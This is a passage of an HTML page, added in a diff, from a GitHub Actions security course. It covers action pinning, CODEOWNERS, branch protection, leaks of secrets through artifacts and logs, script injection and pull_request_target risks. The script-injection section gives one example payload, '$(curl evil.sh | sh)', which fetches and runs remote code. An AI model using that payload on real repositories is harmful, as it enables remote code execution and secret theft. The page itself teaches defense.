+          <tr><td>Pinning target</td><td>Pin to the SHA of a reviewed release — never a branch (<code>@main</code>) or a floating major tag for untrusted authors.</td></tr>
+          <tr><td>Source transparency</td><td>Is it a composite/JS action you can read, or a Docker action pulling an opaque image? Prefer readable source.</td></tr>
+          <tr><td>Network calls</td><td>Does the action phone home or download binaries at run time? Each is an exfiltration/tampering channel.</td></tr>
+          <tr><td>Token usage</td><td>Does it need <code>GITHUB_TOKEN</code>, and at what scope? Pass the minimum; never blanket-forward all secrets.</td></tr>
+          <tr><td>Transitive actions</td><td>Composite actions can call further actions — pin those too, or the chain is unpinned.</td></tr>
+          <tr><td>Maintenance signal</td><td>Verified creator badge, release cadence, open CVEs, responsiveness to security reports.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout danger">
+        <div class="h">🛑 Tags are mutable; SHAs are not</div>
+        <p>The 2025 <code>tj-actions/changed-files</code> incident showed the risk: an attacker retro-actively repointed version <b>tags</b> to a malicious commit, and every workflow using <code>@v<i>N</i></code> silently pulled it and leaked secrets into logs. A full-length commit SHA cannot be moved, so <code>uses: owner/action@<i>&lt;40-char-sha&gt;</i></code> is the only pin that is truly immutable. Add a trailing comment with the human-readable version for maintainability.</p>
+      </div>
+
+      <h3>7.3 · CODEOWNERS for workflows</h3>
+      <p>Anyone who can edit <code>.github/workflows/**</code> can add a step that exfiltrates secrets or grants itself write. Put the workflow directory (and the CODEOWNERS file itself) under required review, then turn on “Require review from Code Owners” in branch protection.</p>
+
+      <div class="code-head"><span>.github/CODEOWNERS</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-text"># Any change to CI or Actions config needs platform-security sign-off
+/.github/workflows/    @acme/platform-security
+/.github/actions/      @acme/platform-security
+/.github/CODEOWNERS    @acme/platform-security</code></pre>
+
+      <h3>7.4 · Branch protection &amp; required status checks</h3>
+      <p>Branch protection (or the newer <b>rulesets</b>) is what makes CI a gate rather than a suggestion. Combine these on your default and release branches:</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Rule</th><th>Effect</th></tr></thead>
+        <tbody>
+          <tr><td>Require a pull request before merging</td><td>No direct pushes to <code>main</code>; all change flows through review.</td></tr>
+          <tr><td>Require status checks to pass</td><td>Named CI jobs (build/test/scan) must be green before merge is allowed.</td></tr>
+          <tr><td>Require branches up to date</td><td>Forces re-run against the latest base — prevents “green but stale” merges.</td></tr>
+          <tr><td>Require review from Code Owners</td><td>Ties workflow/security-sensitive paths to the right approvers.</td></tr>
+          <tr><td>Dismiss stale approvals on new commits</td><td>Re-review after a push stops approve-then-inject.</td></tr>
+          <tr><td>Include administrators / block force-push</td><td>Removes the “admins bypass everything” escape hatch.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout warn">
+        <div class="h">⚠️ A check only gates if it is <i>required</i></div>
+        <p>Adding a workflow does not gate merges by itself — the check must be <b>marked required</b> by exact job name in branch protection. And a required check that <b>never runs</b> for a given PR (e.g. filtered out by <code>paths:</code>) can leave the PR stuck as “Expected — waiting for status.” Use path filters and required checks deliberately so they agree.</p>
+      </div>
+
+      <h3>7.5 · Secret scanning &amp; push protection</h3>
+      <p>Defense in depth for the inevitable accidental commit. <b>Secret scanning</b> detects known credential patterns already in history; <b>push protection</b> blocks the commit <i>before</i> it lands.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Feature</th><th>When it acts</th><th>Outcome</th></tr></thead>
+        <tbody>
+          <tr><td>Secret scanning (alerts)</td><td>After push, scans history</td><td>Opens an alert; many partners auto-revoke on notification.</td></tr>
+          <tr><td>Push protection</td><td>At <code>git push</code> time</td><td>Rejects the push containing a detected secret unless explicitly bypassed (with a reason).</td></tr>
+          <tr><td>Partner/custom patterns</td><td>Both above</td><td>Extends detection to your own token formats.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout tip">
+        <div class="h">💡 A committed secret is a burned secret</div>
+        <p>If a real credential reaches a branch — even briefly, even if you force-push it away — treat it as compromised and <b>rotate it immediately</b>. Git history, forks, caches, and CI logs may all retain it. Scrubbing history is cleanup, not remediation; rotation is the fix.</p>
+      </div>
+
+      <h2>8 · Secret handling do's &amp; don'ts</h2>
+      <div class="callout danger">
+        <div class="h">🛑 Rules for handling secrets</div>
+        <p><b>Never</b> <code>echo</code>, <code>print</code>, or <code>cat</code> a secret — masking only catches exact matches, not transformed values (base64, JSON-embedded, URL-encoded). <b>Beware structured secrets:</b> a JSON blob logged field-by-field bypasses masking. <b>Do not pass secrets to untrusted third-party actions</b> — they run with whatever you hand them. <b>Store production secrets as environment secrets</b> gated by approvals, not as loose repository secrets. If you must mask a derived value at run time, emit <code>echo "::add-mask::$derived"</code> so the runner redacts it from that point on.</p>
+      </div>
+
+      <h3>8.1 · Artifact &amp; log leakage</h3>
+      <p>Masking only protects the <b>live log stream</b>. Secrets escape through side channels that masking never touches — uploaded artifacts, cache entries, environment dumps, and core dumps. Audit what leaves the runner.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Leak channel</th><th>How it happens</th><th>Mitigation</th></tr></thead>
+        <tbody>
+          <tr><td>Uploaded artifacts</td><td><code>upload-artifact</code> on a broad path (<code>.</code> or <code>./</code>) sweeps up <code>.npmrc</code>, <code>.env</code>, kubeconfig, <code>~/.aws</code>.</td><td>Upload explicit files only; never the whole workspace. Add a <code>.gitignore</code>-style exclude.</td></tr>
+          <tr><td>Actions cache</td><td>A cached <code>node_modules</code> or build dir contains a token-bearing config.</td><td>Exclude credential files from cache paths; scope cache keys.</td></tr>
+          <tr><td>Environment dump</td><td><code>env</code>, <code>printenv</code>, or <code>set -x</code> prints every variable including mapped secrets.</td><td>Avoid <code>set -x</code> around secret steps; don't dump env.</td></tr>
+          <tr><td>Debug logging</td><td>Step-debug (<code>ACTIONS_STEP_DEBUG</code>) and verbose tool output expose more.</td><td>Restrict who can enable debug; review logs before sharing.</td></tr>
+          <tr><td>Third-party telemetry</td><td>An action posts diagnostics/env to an external endpoint.</td><td>Review network behavior; pin &amp; least-privilege.</td></tr>
+          <tr><td>Log retention &amp; public repos</td><td>Logs/artifacts on a public repo are world-readable.</td><td>Assume public logs are public forever; rotate on exposure.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout danger">
+        <div class="h">🛑 Artifacts are not masked</div>
+        <p>The <code>***</code> redaction applies to console output <b>only</b>. A file written to disk and uploaded as an artifact keeps the secret in <b>plaintext</b>, downloadable by anyone with read access for the full retention window. The same is true of the Actions cache. Write credentials to ephemeral locations, and upload named result files — not directories.</p>
+      </div>
+
+      <h2>9 · Script injection risk</h2>
+      <div class="callout warn">
+        <div class="h">⚠️ Untrusted input in <code>run:</code> is code execution</div>
+        <p>Interpolating attacker-controlled fields — a PR title, branch name, issue body — directly into a shell <code>run:</code> lets them inject commands. A title of <code>$(curl evil.sh | sh)</code> executes on your runner with your token.</p>
+      </div>
+
+      <div class="code-head"><span>injection-safe.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml"># ❌ DANGEROUS — title is spliced into the shell command
+- run: echo "PR title is ${{ github.event.pull_request.title }}"
+
+# ✅ SAFE — pass through env, then reference the shell variable (quoted)
+- env:
+    PR_TITLE: ${{ github.event.pull_request.title }}
+  run: echo "PR title is $PR_TITLE"</code></pre>
+      <p>The safe pattern works because the untrusted value becomes an environment variable set by the runner, not part of the command GitHub expands before the shell ever sees it. Always quote the shell reference (<code>"$PR_TITLE"</code>) so word-splitting cannot re-introduce the problem.</p>
+
+      <h3>9.1 · The untrusted-input catalogue</h3>
+      <p>Any field an outside contributor can control is untrusted. These are the classic injection carriers — never splice them straight into <code>run:</code>, <code>script:</code>, or an action input that reaches a shell. Route them through <code>env:</code> first.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Context expression</th><th>Attacker controls</th></tr></thead>
+        <tbody>
+          <tr><td><code>github.event.pull_request.title</code></td><td>PR title text</td></tr>
+          <tr><td><code>github.event.pull_request.body</code></td><td>PR description</td></tr>
+          <tr><td><code>github.event.pull_request.head.ref</code></td><td>Source branch name</td></tr>
+          <tr><td><code>github.event.pull_request.head.label</code></td><td>fork:branch label</td></tr>
+          <tr><td><code>github.head_ref</code></td><td>Head branch on PR events</td></tr>
+          <tr><td><code>github.event.issue.title</code> / <code>.body</code></td><td>Issue text</td></tr>
+          <tr><td><code>github.event.comment.body</code></td><td>Issue/PR/review comment</td></tr>
+          <tr><td><code>github.event.review.body</code></td><td>Review comment text</td></tr>
+          <tr><td><code>github.event.commits[*].message</code></td><td>Commit messages</td></tr>
+          <tr><td><code>github.event.commits[*].author.email/name</code></td><td>Commit author identity</td></tr>
+          <tr><td><code>github.event.pull_request.head.repo.*</code></td><td>Fork repo name/description/homepage</td></tr>
+          <tr><td><code>github.event.discussion.title</code> / <code>.body</code></td><td>Discussion text</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout tip">
+        <div class="h">💡 Three defenses, layered</div>
+        <p><b>1)</b> Pass untrusted data via <code>env:</code> and reference quoted shell vars. <b>2)</b> Prefer well-scoped actions over hand-rolled <code>run:</code> for handling event data (they parameterize inputs, not interpolate them). <b>3)</b> In <code>actions/github-script</code>, read values from <code>context.payload</code> at run time rather than templating <code>${{ }}</code> into the script body — the payload arrives as data, never as code.</p>
+      </div>
+
+      <h2>10 · Danger recap: <code>pull_request_target</code></h2>
+      <p>This trigger is the source of most high-severity Actions incidents, so it earns its own recap. Unlike <code>pull_request</code>, <code>pull_request_target</code> runs in the context of the <b>base repository</b> — with a <b>read/write token and full access to secrets</b> — but is triggered by pull requests <i>from forks you do not control</i>.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th></th><th><code>pull_request</code></th><th><code>pull_request_target</code></th></tr></thead>
+        <tbody>
+          <tr><td>Workflow file used</td><td>From the PR head</td><td>From the base branch</td></tr>
+          <tr><td>Token for fork PRs</td><td>Read-only</td><td>Read/write</td></tr>
+          <tr><td>Secrets for fork PRs</td><td>None</td><td>Available</td></tr>
+          <tr><td>Default checked-out code</td><td>PR head (untrusted)</td><td>Base branch (trusted)</td></tr>
+          <tr><td>Primary risk</td><td>Low</td><td>Running untrusted code with secrets</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout danger">
+        <div class="h">🛑 The lethal combination</div>
+        <p><code>pull_request_target</code> <b>+</b> an explicit <code>actions/checkout</code> of the PR head (<code>ref: ${{ github.event.pull_request.head.sha }}</code>) <b>+</b> running that code (<code>npm ci</code>, build scripts, test hooks) = executing attacker code <b>with your secrets and write token</b>. If you must use it (e.g. to label fork PRs or comment), do <b>not</b> check out or execute head code, keep <code>permissions</code> minimal, and consider requiring a maintainer label before the sensitive job runs. When in doubt, split: a low-privilege <code>pull_request</code> job builds an artifact, and a separate trusted workflow processes it.</p>
+      </div>
+
+      <h2>11 · Check Yourself — Q&amp;A</h2>
+
+      <details class="qa"><summary><span class="q">Q</span> What is the <code>GITHUB_TOKEN</code> and what is its default lifetime? <span class="level basic">basic</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>It is an installation access token GitHub automatically creates for each workflow run, exposed as <code>secrets.GITHUB_TOKEN</code> / <code>github.token</code>. It authenticates to the current repository's Git and API. It is minted when the job starts and <b>revoked when the job completes</b> (max 24 hours) — you never store or rotate it.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> How do you enforce least privilege for that token? <span class="level inter">inter</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>Use the <code>permissions</code> key. Set <code>permissions: {}</code> (or <code>read-all</code>) at the workflow level as a deny-by-default baseline, then grant the minimum scopes each job needs at the job level — e.g. <code>contents: read</code> for a test job, <code>contents: write</code> only on the release job. Declaring any block turns every unlisted scope into <code>none</code>.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> What problem does OIDC solve? <span class="level adv">adv</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>It eliminates long-lived cloud credentials stored as secrets. Instead, the job requests a short-lived, GitHub-signed JWT describing the run; the cloud provider trusts GitHub as an identity provider and exchanges the token for temporary credentials only when the token's claims (issuer, <code>sub</code> = repo/branch/environment) match a federated trust policy. Nothing standing to leak, and trust is scoped to specific branches or environments.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> How do you prevent script injection from a PR title? <span class="level inter">inter</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>Never interpolate <code>${{ github.event.pull_request.title }}</code> directly into a <code>run:</code> command. Map it into an <code>env:</code> variable and reference the quoted shell variable (<code>"$PR_TITLE"</code>) instead. The runner sets the env var after expression expansion, so the untrusted text is never parsed as shell.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> Where should production secrets live? <span class="level basic">basic</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>In <b>environment secrets</b> attached to a protected <code>production</code> environment, gated by required reviewers, wait timers, and allowed-branch rules — not as loose repository secrets. This ties access to an approval and limits which refs can even request them. Better still, use OIDC so no static production credential exists at all.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> Why pin actions to a commit SHA instead of a tag? <span class="level inter">inter</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>Tags (<code>@v4</code>) and branches are <b>mutable</b> — the action's owner (or an attacker who compromises it) can repoint them to new code, and every consumer silently pulls it on the next run. A full 40-character commit SHA is <b>immutable</b>: <code>uses: actions/checkout@&lt;sha&gt;</code> always resolves to exactly the code you reviewed. Pair it with Dependabot (<code>github-actions</code> ecosystem) to bump the pinned SHA when security fixes land, and add a comment noting the human-readable version.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> Give the four <code>sub</code>-claim formats and why the <code>aud</code> claim matters. <span class="level adv">adv</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>Branch: <code>repo:OWNER/REPO:ref:refs/heads/BRANCH</code>; tag: <code>repo:OWNER/REPO:ref:refs/tags/TAG</code>; environment: <code>repo:OWNER/REPO:environment:ENV</code>; pull request: <code>repo:OWNER/REPO:pull_request</code>. The cloud trust policy must also assert the <b>audience</b> (<code>aud</code>) — e.g. <code>sts.amazonaws.com</code> on AWS — so a token minted for a different audience cannot be replayed. Always pin the full <code>repo:OWNER/REPO</code> prefix and prefer exact matches (<code>StringEquals</code>) over wildcards so only your specific ref/environment can federate in.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> Does log masking make it safe to write a secret to an uploaded artifact? <span class="level inter">inter</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>No. Masking (<code>***</code>) redacts only the <b>live console log stream</b>; it does not touch files on disk. A secret written to a file and uploaded via <code>upload-artifact</code> — or stored in the Actions cache — is retained in <b>plaintext</b> and downloadable for the whole retention window. Upload named result files, never the whole workspace, and keep credential files (<code>.npmrc</code>, <code>.env</code>, <code>~/.aws</code>) out of both artifact paths and cache paths.</p></div></details>
+
+      <details class="qa"><summary><span class="q">Q</span> Why is <code>pull_request_target</code> plus checking out the PR head so dangerous? <span class="level adv">adv</span><span class="chev">›</span></summary><div class="answer"><span class="a-badge">A</span><p>Because <code>pull_request_target</code> runs with the base repo's <b>read/write token and full secret access</b>, yet the pull request comes from a fork you do not control. If you then check out and execute the PR head (build scripts, <code>npm ci</code>, test hooks), you are running an outsider's code with your credentials — a direct exfiltration path. Safe use of the trigger means <b>not</b> executing head code: label/comment only, keep <code>permissions</code> minimal, optionally require a maintainer label, or split into a low-privilege build job and a separate trusted job that consumes its artifact.</p></div></details>
+
+      <div class="pager">
+        <a class="prev" href="06-runners-environments.html"><small>← Previous</small><b>06 · Runners &amp; Environments</b></a>
+        <a class="next" href="08-advanced-patterns.html"><small>Next →</small><b>08 · Advanced Patterns</b></a>
+      </div>
+      <p class="foot">Module 07 of 10 · GitHub Actions Zero to Hero</p>
+    </main>
+  </div>
+</div>
+<script src="assets/app.js"></script>
+</body>
+</html>
